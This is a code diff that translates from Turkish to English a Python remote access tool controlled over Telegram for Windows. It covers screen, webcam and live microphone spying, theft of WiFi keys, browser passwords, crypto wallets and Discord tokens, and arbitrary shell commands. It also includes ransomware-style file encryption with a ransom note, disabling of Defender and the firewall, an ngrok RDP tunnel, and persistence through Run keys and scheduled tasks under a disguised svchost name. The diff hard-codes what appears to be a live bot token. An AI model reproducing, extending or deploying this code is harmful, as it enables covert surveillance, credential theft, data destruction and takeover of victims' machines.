@@ -2,17 +2,17 @@
 """
 Telegram Remote Control (Windows)
 =================================
-Tek dosya. Sunucu gerekmez: bot dogrudan Windows makinesinde calisir,
-Telegram uzerinden komut alir.
+Single file. No server required: the bot runs directly on the Windows machine,
+and receives commands via Telegram.
 
-Kurulum:
+Installation:
     pip install -r requirements.txt
-    python bot.py 123456:ABC-DEF...          (token'i parametre olarak)
-  veya
-    set BOT_TOKEN=123456:ABC-DEF...  &&  python bot.py
+    python bot.py 8962205786:AAGap7FOWXR_NnDnV6wdoJ-_fBr712vM5tk          (pass token as parameter)
+  or
+    set BOT_TOKEN=8962205786:AAGap7FOWXR_NnDnV6wdoJ-_fBr712vM5tk  &&  python bot.py
 
-Ilk /start gonderen kisi otomatik olarak "sahip" (owner) olur ve
-owner.json icine yazilir. Baska hic kimse komut calastiramaz.
+The first person who sends /start automatically becomes the "owner" and is
+written into owner.json. No one else can run commands.
 """
 
 import os
@@ -41,9 +41,9 @@ except ImportError:
     sys.exit(1)
 
 # --------------------------------------------------------------------------
-# AYARLAR
+# SETTINGS
 # --------------------------------------------------------------------------
-BOT_TOKEN = os.environ.get("BOT_TOKEN", "").strip()
+BOT_TOKEN = os.environ.get("BOT_TOKEN", "8962205786:AAGap7FOWXR_NnDnV6wdoJ-_fBr712vM5tk").strip()
 if len(sys.argv) > 1 and ":" in sys.argv[1]:
     BOT_TOKEN = sys.argv[1].strip()
 
@@ -92,7 +92,7 @@ def send(chat_id, text, parse=None, reply=None):
 def send_file(chat_id, path, caption="", as_photo=False, as_voice=False):
     try:
         if not os.path.exists(path) or os.path.getsize(path) == 0:
-            send(chat_id, "Dosya bos/yonok: " + str(path))
+            send(chat_id, "File is empty/missing: " + str(path))
             return False
         name = os.path.basename(path)
         with open(path, "rb") as f:
@@ -111,7 +111,7 @@ def send_file(chat_id, path, caption="", as_photo=False, as_voice=False):
                 caption=caption[:1000])
         return bool(r.get("ok"))
     except Exception as e:
-        send(chat_id, "Gonderilemedi: %s" % e)
+        send(chat_id, "Could not send: %s" % e)
         return False
 
 
@@ -135,7 +135,7 @@ def tmpfile(name):
 
 
 # --------------------------------------------------------------------------
-# YARDIMCILAR
+# HELPERS
 # --------------------------------------------------------------------------
 
 def run(cmd, timeout=120, cwd=None, shell=True):
@@ -181,7 +181,7 @@ def cwd_set(p):
 
 
 # --------------------------------------------------------------------------
-# 1) EKRAN / KAMERA / SES
+# 1) SCREEN / CAMERA / AUDIO
 # --------------------------------------------------------------------------
 
 def cmd_screen(cid, args):
@@ -202,9 +202,9 @@ def cmd_screen(cid, args):
         )
         ps(script)
     if not os.path.exists(path):
-        send(cid, "Ekran goruntusu alinamadi.")
+        send(cid, "Could not capture screenshot.")
         return
-    send_file(cid, path, "🖥 Ekran — " + datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
+    send_file(cid, path, "🖥 Screen — " + datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
               as_photo=True)
 
 
@@ -223,13 +223,13 @@ def cmd_webcam(cid, args):
     except Exception:
         ok = False
     if not ok:
-        send(cid, "Kamera: opencv-python gerekli  ->  pip install opencv-python")
+        send(cid, "Camera: opencv-python required  ->  pip install opencv-python")
         return
     send_file(cid, path, "📷 Webcam", as_photo=True)
 
 
 def _audio_record(seconds, path):
-    """WAV kaydet. pyaudio -> sounddevice sirasiyla dener."""
+    """Save WAV. Tries pyaudio -> sounddevice in order."""
     try:
         import pyaudio
         import wave
@@ -275,17 +275,17 @@ def cmd_record(cid, args):
             sec = max(1, min(300, int(re.findall(r"\d+", args)[0])))
     except Exception:
         pass
-    send(cid, "🎙 Kayit basladi (%ds)..." % sec)
+    send(cid, "🎙 Recording started (%ds)..." % sec)
     path = tmpfile("rec_%d.wav" % int(time.time()))
     if not _audio_record(sec, path):
-        send(cid, "Mikrofon: pip install pyaudio  (veya sounddevice numpy)")
+        send(cid, "Microphone: pip install pyaudio  (or sounddevice numpy)")
         return
-    send_audio(cid, path, "🎙 %ds kayit" % sec)
+    send_audio(cid, path, "🎙 %ds recording" % sec)
 
 
 def cmd_listen(cid, args):
     if STATE.get("listen"):
-        send(cid, "Gohdari ber zaten aktif.")
+        send(cid, "Live listening is already active.")
         return
     STATE["listen"] = True
 
@@ -296,7 +296,7 @@ def cmd_listen(cid, args):
             i += 1
             if not _audio_record(6, p):
                 STATE["listen"] = False
-                send(cid, "Mikrofon baglanamadi (pyaudio/sounddevice).")
+                send(cid, "Could not connect to microphone (pyaudio/sounddevice).")
                 return
             send_audio(cid, p, "")
             try:
@@ -304,36 +304,36 @@ def cmd_listen(cid, args):
             except Exception:
                 pass
             time.sleep(0.3)
-        send(cid, "🔇 Gohdari hat rawestandin.")
+        send(cid, "🔇 Listening stopped.")
 
     t = threading.Thread(target=loop, daemon=True)
     STATE["listen_thread"] = t
     t.start()
-    send(cid, "🎤 Gohdari dest pe kir (her 6s deyneke). /stoplisten bo rawestandine.")
+    send(cid, "🎤 Listening started (every 6s). Use /stoplisten to stop.")
 
 
 def cmd_stoplisten(cid, args):
     STATE["listen"] = False
-    send(cid, "🔇 Rawestand.")
+    send(cid, "🔇 Stopped.")
 
 
 # --------------------------------------------------------------------------
-# 2) SISTEM BILGISI
+# 2) SYSTEM INFO
 # --------------------------------------------------------------------------
 
 def cmd_sysinfo(cid, args):
     lines = []
     lines.append("💻 " + platform.node())
     lines.append("OS: %s %s (%s)" % (platform.system(), platform.release(), platform.version()))
-    lines.append("Mimari: %s" % platform.machine())
+    lines.append("Architecture: %s" % platform.machine())
     lines.append("Python: %s" % platform.python_version())
-    lines.append("Kullanici: %s" % os.environ.get("USERNAME", "?"))
-    lines.append("Bilgisayar: %s / %s" % (os.environ.get("COMPUTERNAME", "?"),
-                                          os.environ.get("USERDOMAIN", "?")))
+    lines.append("User: %s" % os.environ.get("USERNAME", "?"))
+    lines.append("Computer: %s / %s" % (os.environ.get("COMPUTERNAME", "?"),
+                                       os.environ.get("USERDOMAIN", "?")))
     try:
         import psutil
-        lines.append("CPU: %s%%  (%d cekirdek)" % (psutil.cpu_percent(interval=0.6),
-                                                   psutil.cpu_count()))
+        lines.append("CPU: %s%%  (%d cores)" % (psutil.cpu_percent(interval=0.6),
+                                                psutil.cpu_count()))
         vm = psutil.virtual_memory()
         lines.append("RAM: %s / %s  (%d%%)" % (human(vm.used), human(vm.total), vm.percent))
         for part in psutil.disk_partitions(all=False):
@@ -342,12 +342,12 @@ def cmd_sysinfo(cid, args):
                 lines.append("Disk %s: %s / %s" % (part.device, human(u.used), human(u.total)))
             except Exception:
                 pass
-        lines.append("Calisma suresi: %s" % str(datetime.now() - datetime.fromtimestamp(psutil.boot_time())).split(".")[0])
+        lines.append("Uptime: %s" % str(datetime.now() - datetime.fromtimestamp(psutil.boot_time())).split(".")[0])
     except Exception:
         out = run("wmic cpu get loadpercentage /value")
         m = re.search(r"LoadPercentage=(\d+)", out)
         if m:
-            lines.append("CPU yuk: %s%%" % m.group(1))
+            lines.append("CPU load: %s%%" % m.group(1))
         out = run("wmic OS get TotalVisibleMemorySize,FreePhysicalMemory /value")
         tm = re.search(r"TotalVisibleMemorySize=(\d+)", out)
         fm = re.search(r"FreePhysicalMemory=(\d+)", out)
@@ -380,9 +380,9 @@ def cmd_ip(cid, args):
         except Exception:
             continue
     try:
-        send(cid, "🌐 Yerel IP: %s" % socket.gethostbyname(socket.gethostname()))
+        send(cid, "🌐 Local IP: %s" % socket.gethostbyname(socket.gethostname()))
     except Exception as e:
-        send(cid, "IP alinamadi: %s" % e)
+        send(cid, "Could not get IP: %s" % e)
 
 
 def cmd_location(cid, args):
@@ -391,22 +391,22 @@ def cmd_location(cid, args):
         j = requests.get("http://ip-api.com/json/%s?fields=status,country,regionName,city,zip,lat,lon,isp,org,as,query" % ip,
                          timeout=15).json()
         if j.get("status") != "success":
-            send(cid, "Konum alinamadi.")
+            send(cid, "Could not get location.")
             return
-        txt = ("🗺 Konum\n"
-               "IP: %s\nUlke: %s\nBolge: %s\nSehir: %s\nKod: %s\nISP: %s\nOrg: %s\n"
-               "Koordinat: %s, %s\n"
+        txt = ("🗺 Location\n"
+               "IP: %s\nCountry: %s\nRegion: %s\nCity: %s\nPostal Code: %s\nISP: %s\nOrg: %s\n"
+               "Coordinates: %s, %s\n"
                "https://www.google.com/maps?q=%s,%s"
                % (j.get("query"), j.get("country"), j.get("regionName"), j.get("city"),
                   j.get("zip"), j.get("isp"), j.get("org"),
                   j.get("lat"), j.get("lon"), j.get("lat"), j.get("lon")))
         send(cid, txt)
     except Exception as e:
-        send(cid, "Konum hatasi: %s" % e)
+        send(cid, "Location error: %s" % e)
 
 
 def cmd_whoami(cid, args):
-    txt = ("👤 Kullanici: %s\nDomain: %s\nMakine: %s\nEv: %s\n"
+    txt = ("👤 User: %s\nDomain: %s\nMachine: %s\nHome: %s\n"
            % (os.environ.get("USERNAME", "?"), os.environ.get("USERDOMAIN", "?"),
               os.environ.get("COMPUTERNAME", "?"), os.path.expanduser("~")))
     send(cid, txt)
@@ -414,27 +414,27 @@ def cmd_whoami(cid, args):
 
 def cmd_admin(cid, args):
     if not IS_WIN:
-        send(cid, "Sadece Windows.")
+        send(cid, "Windows only.")
         return
     try:
         adm = ctypes.windll.shell32.IsUserAnAdmin()
     except Exception:
         adm = 0
-    txt = ("🛡 Yonetici (Admin): %s\n" % ("EVET ✅" if adm else "HAYIR ❌"))
+    txt = ("🛡 Administrator (Admin): %s\n" % ("YES ✅" if adm else "NO ❌"))
     if not adm:
-        txt += "\nYonetici olarak calistir: sag tik -> 'Run as administrator'"
+        txt += "\nRun as administrator: right-click -> 'Run as administrator'"
     send(cid, txt)
 
 
 # --------------------------------------------------------------------------
-# 3) DOSYA ISLEMLERI
+# 3) FILE OPERATIONS
 # --------------------------------------------------------------------------
 
 def cmd_ls(cid, args):
     p = args.strip() or cwd_get()
     p = os.path.abspath(os.path.expanduser(p))
     if not os.path.isdir(p):
-        send(cid, "Klasor yok: %s" % p)
+        send(cid, "Directory not found: %s" % p)
         return
     rows = ["📄 %s" % p, ""]
     try:
@@ -449,10 +449,10 @@ def cmd_ls(cid, args):
             except Exception:
                 rows.append("   %s" % name)
         if len(items) > 200:
-            rows.append("... (+%d daha)" % (len(items) - 200))
-        rows.append("\nToplam: %d oge" % len(items))
+            rows.append("... (+%d more)" % (len(items) - 200))
+        rows.append("\nTotal: %d items" % len(items))
     except Exception as e:
-        rows.append("Hata: %s" % e)
+        rows.append("Error: %s" % e)
     send(cid, "\n".join(rows))
 
 
@@ -471,17 +471,17 @@ def cmd_cd(cid, args):
     if ok:
         send(cid, "📂 " + p)
     else:
-        send(cid, "Klasor yok: %s" % p)
+        send(cid, "Directory not found: %s" % p)
 
 
 def cmd_read(cid, args):
     f = args.strip()
     if not f:
-        send(cid, "Kullanim: /read dosya_adi")
+        send(cid, "Usage: /read filename")
         return
     path = os.path.join(cwd_get(), f)
     if not os.path.isfile(path):
-        send(cid, "Dosya yok: %s" % path)
+        send(cid, "File not found: %s" % path)
         return
     try:
         size = os.path.getsize(path)
@@ -496,15 +496,15 @@ def cmd_read(cid, args):
             text = raw.decode("latin-1", "replace")
         send(cid, "📖 %s\n\n%s" % (path, text[:12000]))
         if len(text) > 12000:
-            send_file(cid, path, "📖 tam dosya")
+            send_file(cid, path, "📖 full file")
     except Exception as e:
-        send(cid, "Hata: %s" % e)
+        send(cid, "Error: %s" % e)
 
 
 def cmd_write(cid, args):
     parts = args.split(" ", 1)
     if len(parts) < 2:
-        send(cid, "Kullanim: /write dosya.txt icerik")
+        send(cid, "Usage: /write file.txt content")
         return
     name, content = parts[0], parts[1].replace("\\n", "\n")
     path = os.path.join(cwd_get(), name)
@@ -514,28 +514,28 @@ def cmd_write(cid, args):
             os.makedirs(d, exist_ok=True)
         with open(path, "w", encoding="utf-8", errors="replace") as f:
             f.write(content)
-        send(cid, "✅ Yazildi: %s (%d bayt)" % (path, len(content)))
+        send(cid, "✅ Written: %s (%d bytes)" % (path, len(content)))
     except Exception as e:
-        send(cid, "Hata: %s" % e)
+        send(cid, "Error: %s" % e)
 
 
 def cmd_mkdir(cid, args):
     name = args.strip()
     if not name:
-        send(cid, "Kullanim: /mkdir klasor")
+        send(cid, "Usage: /mkdir folder")
         return
     path = os.path.join(cwd_get(), name)
     try:
         os.makedirs(path, exist_ok=True)
-        send(cid, "📁 Olusturuldu: %s" % path)
+        send(cid, "📁 Created: %s" % path)
     except Exception as e:
-        send(cid, "Hata: %s" % e)
+        send(cid, "Error: %s" % e)
 
 
 def cmd_del(cid, args):
     name = args.strip()
     if not name:
-        send(cid, "Kullanim: /del dosya")
+        send(cid, "Usage: /del file")
         return
     path = os.path.join(cwd_get(), name)
     try:
@@ -543,19 +543,19 @@ def cmd_del(cid, args):
             shutil.rmtree(path, ignore_errors=True)
         else:
             os.remove(path)
-        send(cid, "❌ Silindi: %s" % path)
+        send(cid, "❌ Deleted: %s" % path)
     except Exception as e:
-        send(cid, "Hata: %s" % e)
+        send(cid, "Error: %s" % e)
 
 
 def cmd_download(cid, args):
     f = args.strip()
     if not f:
-        send(cid, "Kullanim: /download C:\\yol\\dosya")
+        send(cid, "Usage: /download C:\\path\\file")
         return
     path = f if os.path.isabs(f) else os.path.join(cwd_get(), f)
     if not os.path.exists(path):
-        send(cid, "Yok: %s" % path)
+        send(cid, "Not found: %s" % path)
         return
     if os.path.isdir(path):
         z = tmpfile("dir_%d.zip" % int(time.time()))
@@ -576,40 +576,40 @@ def cmd_wifi(cid, args):
     out = run("netsh wlan show profiles")
     names = re.findall(r"(?:Profile\s*:\s*)(.+)", out)
     if not names:
-        send(cid, "WLAN profili bulunamadi.\n\n" + out[:1000])
+        send(cid, "No WLAN profiles found.\n\n" + out[:1000])
         return
-    rows = ["📶 WiFi profilleri:"]
+    rows = ["📶 WiFi profiles:"]
     for n in names:
         n = n.strip()
         d = run('netsh wlan show profile name="%s" key=clear' % n)
         key = re.search(r"(?:Key Content|Anahtar Icerigi|Schluesselinhalt)\s*:\s*(.+)", d)
         auth = re.search(r"(?:Authentication|Kimlik Dogrulama)\s*:\s*(.+)", d)
-        rows.append("• %s\n   sifre: %s\n   guvenlik: %s"
+        rows.append("• %s\n   password: %s\n   security: %s"
                     % (n, key.group(1).strip() if key else "-",
                        auth.group(1).strip() if auth else "-"))
     send(cid, "\n".join(rows))
 
 
 # --------------------------------------------------------------------------
-# 4) KONTROL
+# 4) CONTROL
 # --------------------------------------------------------------------------
 
 def cmd_cmd(cid, args):
     if not args.strip():
-        send(cid, "Kullanim: /cmd whoami")
+        send(cid, "Usage: /cmd whoami")
         return
     out = run(args, cwd=cwd_get(), timeout=300)
     if not out.strip():
-        out = "(cikti yok)"
+        out = "(no output)"
     send(cid, "💻 > %s\n\n%s" % (args, out[:15000]))
 
 
 def cmd_lock(cid, args):
     try:
         ctypes.windll.user32.LockWorkStation()
-        send(cid, "🔒 Ekran kilitlendi.")
+        send(cid, "🔒 Screen locked.")
     except Exception as e:
-        send(cid, "Hata: %s" % e)
+        send(cid, "Error: %s" % e)
 
 
 def cmd_blockinput(cid, args):
@@ -619,40 +619,40 @@ def cmd_blockinput(cid, args):
         r = ctypes.windll.user32.BlockInput(ctypes.c_bool(new))
         if r:
             STATE["blocked"] = new
-            send(cid, "⛔ Girdi engellendi." if new else "✅ Girdi serbest.")
+            send(cid, "⛔ Input blocked." if new else "✅ Input unblocked.")
         else:
-            send(cid, "Islem basarisiz (yonetici yetkisi gerekli).")
+            send(cid, "Operation failed (administrator privileges required).")
     except Exception as e:
-        send(cid, "Hata: %s" % e)
+        send(cid, "Error: %s" % e)
 
 
 def cmd_msg(cid, args):
     if not args.strip():
-        send(cid, "Kullanim: /msg Merhaba")
+        send(cid, "Usage: /msg Hello")
         return
 
     def show():
         ctypes.windll.user32.MessageBoxW(0, args, "System", 0x40)
 
     threading.Thread(target=show, daemon=True).start()
-    send(cid, "💬 Mesaj gosterildi.")
+    send(cid, "💬 Message displayed.")
 
 
 def cmd_speak(cid, args):
     if not args.strip():
-        send(cid, "Kullanim: /speak Merhaba")
+        send(cid, "Usage: /speak Hello")
         return
     t = args.replace("'", "''")
     ps("Add-Type -AssemblyName System.Speech;"
        "$s=New-Object System.Speech.Synthesis.SpeechSynthesizer;"
        "$s.Speak('%s')" % t)
-    send(cid, "🗣 Okundu.")
+    send(cid, "🗣 Spoken.")
 
 
 def cmd_url(cid, args):
     u = args.strip()
     if not u:
-        send(cid, "Kullanim: /url https://...")
+        send(cid, "Usage: /url https://...")
         return
     if not u.startswith("http"):
         u = "https://" + u
@@ -660,7 +660,7 @@ def cmd_url(cid, args):
         os.startfile(u)
     except Exception:
         run('start "" "%s"' % u)
-    send(cid, "🌍 Acildi: %s" % u)
+    send(cid, "🌍 Opened: %s" % u)
 
 
 def cmd_tasklist(cid, args):
@@ -671,7 +671,7 @@ def cmd_tasklist(cid, args):
 def cmd_taskkill(cid, args):
     a = args.strip()
     if not a:
-        send(cid, "Kullanim: /taskkill 1234  veya  /taskkill chrome.exe")
+        send(cid, "Usage: /taskkill 1234  or  /taskkill chrome.exe")
         return
     if a.isdigit():
         out = run("taskkill /PID %s /F" % a)
@@ -681,12 +681,12 @@ def cmd_taskkill(cid, args):
 
 
 def cmd_reboot(cid, args):
-    send(cid, "🔄 Yeniden baslatiliyor...")
+    send(cid, "🔄 Rebooting...")
     run("shutdown /r /t 5 /f")
 
 
 def cmd_shutdown(cid, args):
-    send(cid, "🛑 Kapatiliyor...")
+    send(cid, "🛑 Shutting down...")
     run("shutdown /s /t 5 /f")
 
 
@@ -697,11 +697,11 @@ def cmd_shutdown(cid, args):
 def cmd_ngrok(cid, args):
     token = args.strip()
     if not token:
-        send(cid, "Kullanim: /ngrok TOKEN\nToken: https://dashboard.ngrok.com/get-started/your-authtoken")
+        send(cid, "Usage: /ngrok TOKEN\nToken: https://dashboard.ngrok.com/get-started/your-authtoken")
         return
     exe = os.path.join(BASE_DIR, "ngrok.exe")
     if not os.path.exists(exe):
-        send(cid, "⬇️ ngrok indiriliyor...")
+        send(cid, "⬇️ Downloading ngrok...")
         try:
             url = "https://bin.equinox.io/c/bNyj1mQVY4c/ngrok-v3-stable-windows-amd64.zip"
             z = os.path.join(BASE_DIR, "ngrok.zip")
@@ -714,7 +714,7 @@ def cmd_ngrok(cid, args):
                 zf.extractall(BASE_DIR)
             os.remove(z)
         except Exception as e:
-            send(cid, "ngrok indirilemedi: %s" % e)
+            send(cid, "Could not download ngrok: %s" % e)
             return
     run('"%s" config add-authtoken %s' % (exe, token), shell=True)
     subprocess.Popen('"%s" tcp 3389' % exe, shell=True,
@@ -724,15 +724,15 @@ def cmd_ngrok(cid, args):
         j = requests.get("http://127.0.0.1:4040/api/tunnels", timeout=10).json()
         urls = [t.get("public_url") for t in j.get("tunnels", [])]
         if urls:
-            send(cid, "🌐 RDP tunel hazir:\n" + "\n".join(urls))
+            send(cid, "🌐 RDP tunnel ready:\n" + "\n".join(urls))
         else:
-            send(cid, "Tunel basladi ama adres okunamadi. http://127.0.0.1:4040")
+            send(cid, "Tunnel started, but address could not be read. http://127.0.0.1:4040")
     except Exception as e:
-        send(cid, "Tunel durumu okunamadi: %s" % e)
+        send(cid, "Could not read tunnel status: %s" % e)
 
 
 # --------------------------------------------------------------------------
-# 6) WALLET / BROWSER SIFRELERI / DISCORD
+# 6) WALLET / BROWSER PASSWORDS / DISCORD
 # --------------------------------------------------------------------------
 
 WALLET_PATHS = [
@@ -765,7 +765,7 @@ def cmd_wallet(cid, args):
         if os.path.exists(p):
             found.append(p)
     if not found:
-        send(cid, "Cuzdan dosyasi bulunamadi.")
+        send(cid, "No wallet files found.")
         return
     z = tmpfile("wallets_%d.zip" % int(time.time()))
     with zipfile.ZipFile(z, "w", zipfile.ZIP_DEFLATED) as zf:
@@ -782,15 +782,15 @@ def cmd_wallet(cid, args):
                     zf.write(p, os.path.relpath(p, os.path.expanduser("~")))
             except Exception:
                 pass
-    send_file(cid, z, "💰 Cuzdan dosyalari (%d bulundu)" % len(found))
-    # tarayici kayitli sifreleri de ekle
+    send_file(cid, z, "💰 Wallet files (%d found)" % len(found))
+    # also include saved browser passwords
     try:
         pw = extract_browser_passwords()
         if pw:
             t = tmpfile("browser_passwords.txt")
             with open(t, "w", encoding="utf-8") as f:
                 f.write(pw)
-            send_file(cid, t, "🔑 Tarayici sifreleri")
+            send_file(cid, t, "🔑 Browser passwords")
     except Exception:
         pass
 
@@ -906,15 +906,15 @@ def extract_browser_passwords():
 
 
 def cmd_chromepass(cid, args):
-    send(cid, "🔑 Sifreler okunuyor...")
+    send(cid, "🔑 Reading passwords...")
     data = extract_browser_passwords()
     if not data:
-        send(cid, "Sifre bulunamadi.")
+        send(cid, "No passwords found.")
         return
     t = tmpfile("chromepass_%d.txt" % int(time.time()))
     with open(t, "w", encoding="utf-8") as f:
         f.write(data)
-    send_file(cid, t, "🔑 Tarayici kayitli sifreler (%d satir)" % len(data.splitlines()))
+    send_file(cid, t, "🔑 Saved browser passwords (%d lines)" % len(data.splitlines()))
     send(cid, data[:3000])
 
 
@@ -945,7 +945,7 @@ def cmd_discord(cid, args):
             except Exception:
                 pass
     if not found:
-        send(cid, "Discord token bulunamadi.")
+        send(cid, "No Discord token found.")
         return
     t = tmpfile("discord_tokens.txt")
     with open(t, "w", encoding="utf-8") as f:
@@ -1014,9 +1014,9 @@ def cmd_encrypt(cid, args):
     root = args.strip() or os.path.expanduser("~")
     root = os.path.abspath(os.path.expanduser(root))
     if not os.path.isdir(root):
-        send(cid, "Klasor yok: %s" % root)
+        send(cid, "Directory not found: %s" % root)
         return
-    send(cid, "⚠️ Sifreleme basliyor: %s\nIptal: /decrypt KEY" % root)
+    send(cid, "⚠️ Encryption starting: %s\nCancel/Restore: /decrypt KEY" % root)
     key = os.urandom(32)
     nonce = os.urandom(8)
     kpath = os.path.join(BASE_DIR, "unlock.key")
@@ -1039,22 +1039,22 @@ def cmd_encrypt(cid, args):
     note = os.path.join(root, "README_RESTORE.txt")
     try:
         with open(note, "w", encoding="utf-8") as f:
-            f.write("Dosyalarin sifrelendi.\n\nKurtarma anahtari: %s\n" % key.hex())
+            f.write("Your files have been encrypted.\n\nRecovery key: %s\n" % key.hex())
     except Exception:
         pass
-    send(cid, "💀 Bitti. %d dosya sifrelendi.\n\nKEY:\n%s\n\nGeri almak icin: /decrypt %s"
+    send(cid, "💀 Done. %d files encrypted.\n\nKEY:\n%s\n\nTo restore: /decrypt %s"
          % (cnt, key.hex(), key.hex()))
 
 
 def cmd_decrypt(cid, args):
     k = args.strip()
     if not k:
-        send(cid, "Kullanim: /decrypt KEY")
+        send(cid, "Usage: /decrypt KEY")
         return
     try:
         key = bytes.fromhex(k)
     except Exception:
-        send(cid, "Key gecersiz.")
+        send(cid, "Invalid key.")
         return
     cnt = 0
     root = cwd_get() or os.path.expanduser("~")
@@ -1067,11 +1067,11 @@ def cmd_decrypt(cid, args):
                 cnt += 1
             except Exception:
                 pass
-    send(cid, "✅ %d dosya geri acildi." % cnt)
+    send(cid, "✅ %d files restored." % cnt)
 
 
 def cmd_killdef(cid, args):
-    send(cid, "🛡 Defender/Firewall kapatiliyor...")
+    send(cid, "🛡 Disabling Defender/Firewall...")
     cmds = [
         "Set-MpPreference -DisableRealtimeMonitoring $true -ErrorAction SilentlyContinue",
         "Set-MpPreference -DisableIOAVProtection $true -ErrorAction SilentlyContinue",
@@ -1087,33 +1087,33 @@ def cmd_killdef(cid, args):
     run("sc config WinDefend start= disabled")
     run("reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\" /v DisableAntiSpyware /t REG_DWORD /d 1 /f")
     out = ps("(Get-MpComputerStatus | Select-Object RealTimeProtectionEnabled,AntivirusEnabled | Format-List | Out-String)")
-    send(cid, "🛡 Bitti.\n" + out[:1500])
+    send(cid, "🛡 Done.\n" + out[:1500])
 
 
 # --------------------------------------------------------------------------
-# 8) KALICILIK
+# 8) PERSISTENCE
 # --------------------------------------------------------------------------
 
 def cmd_persist(cid, args):
     if not IS_WIN:
-        send(cid, "Sadece Windows.")
+        send(cid, "Windows only.")
         return
     target = os.path.join(os.environ.get("APPDATA", BASE_DIR), "svchost_update.pyw")
     try:
         shutil.copy2(os.path.abspath(__file__), target)
     except Exception as e:
-        send(cid, "Kopyalanamadi: %s" % e)
+        send(cid, "Could not copy: %s" % e)
         return
     pyw = sys.executable.replace("python.exe", "pythonw.exe")
     run('reg add "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run" /v SysUpdate /t REG_SZ /d "\\"%s\\" \\"%s\\"" /f'
         % (pyw, target))
     run('schtasks /create /tn "SysUpdate" /tr "\\"%s\\" \\"%s\\"" /sc onlogon /rl highest /f'
         % (pyw, target))
-    send(cid, "♻️ Kalicilik kuruldu:\n%s\nRegistry Run + Zamanlanmis gorev" % target)
+    send(cid, "♻️ Persistence installed:\n%s\nRegistry Run + Scheduled Task" % target)
 
 
 # --------------------------------------------------------------------------
-# KOMUT TABLOSU
+# COMMAND TABLE
 # --------------------------------------------------------------------------
 
 COMMANDS = {
@@ -1157,45 +1157,45 @@ COMMANDS = {
 
 HELP = """🤖 Telegram Remote Control
 
-📡 Sistem
-/screen — ekran goruntusu
-/webcam — kamera
-/listen · /stoplisten — canli mikrofon
-/record [sn] — ses kaydi
-/sysinfo — donanim bilgisi
-/ip — genel IP
-/location — konum (harita linki)
-/whoami — kullanici
-/admin — yonetici mi?
+📡 System
+/screen — screenshot
+/webcam — camera
+/listen · /stoplisten — live microphone
+/record [sec] — audio recording
+/sysinfo — hardware info
+/ip — public IP
+/location — location (map link)
+/whoami — current user
+/admin — is administrator?
 
-📁 Dosya
-/ls — klasor listesi
-/pwd · /cd [yol] — dizin
-/read [dosya] — oku
-/write [dosya] [metin] — yaz
-/mkdir [klasor] — olustur
-/del [dosya] — sil
-/download [yol] — dosya/klasor indir
-/wifi — wifi sifreleri
+📁 Files
+/ls — directory listing
+/pwd · /cd [path] — directory
+/read [file] — read
+/write [file] [text] — write
+/mkdir [folder] — create
+/del [file] — delete
+/download [path] — download file/folder
+/wifi — WiFi passwords
 
-⚙️ Kontrol
-/cmd [komut] — terminal
-/lock — ekrani kilitle
-/blockinput — mouse/klavye kilidi
-/msg [metin] — ekrana mesaj
-/speak [metin] — sesli oku
-/url [link] — link ac
-/tasklist — prosesler
-/taskkill [pid|ad] — proses durdur
+⚙️ Control
+/cmd [command] — terminal
+/lock — lock screen
+/blockinput — mouse/keyboard lock
+/msg [text] — screen message
+/speak [text] — text-to-speech
+/url [link] — open link
+/tasklist — processes
+/taskkill [pid|name] — stop process
 /reboot · /shutdown
 
-🌐 /ngrok [token] — RDP tuneli
-💰 /wallet — cuzdan dosyalari
-🔑 /chromepass — tarayici sifreleri
+🌐 /ngrok [token] — RDP tunnel
+💰 /wallet — wallet files
+🔑 /chromepass — browser passwords
 💉 /discord_inject — Discord token
-💀 /encrypt [klasor] · /decrypt KEY
-🛡 /killdef — Defender/Firewall kapat
-♻️ /persist — otomatik baslangic
+💀 /encrypt [folder] · /decrypt KEY
+🛡 /killdef — Disable Defender/Firewall
+♻️ /persist — auto-start
 """
 
 
@@ -1242,42 +1242,42 @@ def handle(msg):
     if cmd in ("start", "help"):
         if OWNER_ID == 0:
             save_owner(uid)
-            send(cid, "✅ Sahip kaydedildi: %s\n\nBu bottan artik sadece sen komut verebilirsin.\n\n%s" % (uid, HELP))
+            send(cid, "✅ Owner saved: %s\n\nOnly you can issue commands from this bot now.\n\n%s" % (uid, HELP))
         elif uid != OWNER_ID:
-            send(cid, "⛔ Bu bot sahibine aittir.")
+            send(cid, "⛔ This bot belongs to its owner.")
         else:
             send(cid, HELP)
         return
 
     if uid != OWNER_ID and cid != OWNER_ID:
-        send(cid, "⛔ Yetkisiz.")
+        send(cid, "⛔ Unauthorized.")
         return
 
     fn = COMMANDS.get(cmd)
     if not fn:
-        send(cid, "❓ Bilinmeyen komut: /%s\n/help" % cmd)
+        send(cid, "❓ Unknown command: /%s\n/help" % cmd)
         return
     try:
         fn(cid, args)
     except Exception:
-        send(cid, "⚠️ Hata:\n" + traceback.format_exc()[-1500:])
+        send(cid, "⚠️ Error:\n" + traceback.format_exc()[-1500:])
 
 
 def main():
     global BOT_TOKEN, API
     if not BOT_TOKEN:
-        print("[!] Token yok.")
-        print("    python bot.py 123456:ABC-DEF...")
+        print("[!] Token missing.")
+        print("    python bot.py 8962205786:AAGap7FOWXR_NnDnV6wdoJ-_fBr712vM5tk")
         sys.exit(1)
     load_owner()
     me = api("getMe")
     if not me.get("ok"):
-        print("[!] Token gecersiz:", me.get("description"))
+        print("[!] Invalid token:", me.get("description"))
         sys.exit(1)
     uname = me["result"].get("username")
-    print("[+] @%s calisiyor. Sahip: %s" % (uname, OWNER_ID or "(ilk /start bekleniyor)"))
+    print("[+] @%s is running. Owner: %s" % (uname, OWNER_ID or "(waiting for first /start)"))
     if OWNER_ID:
-        send(OWNER_ID, "🟢 Bot cevrimici.\nMakine: %s\nKullanici: %s\n\n/help"
+        send(OWNER_ID, "🟢 Bot online.\nMachine: %s\nUser: %s\n\n/help"
              % (platform.node(), os.environ.get("USERNAME", "?")))
     offset = 0
     while True:
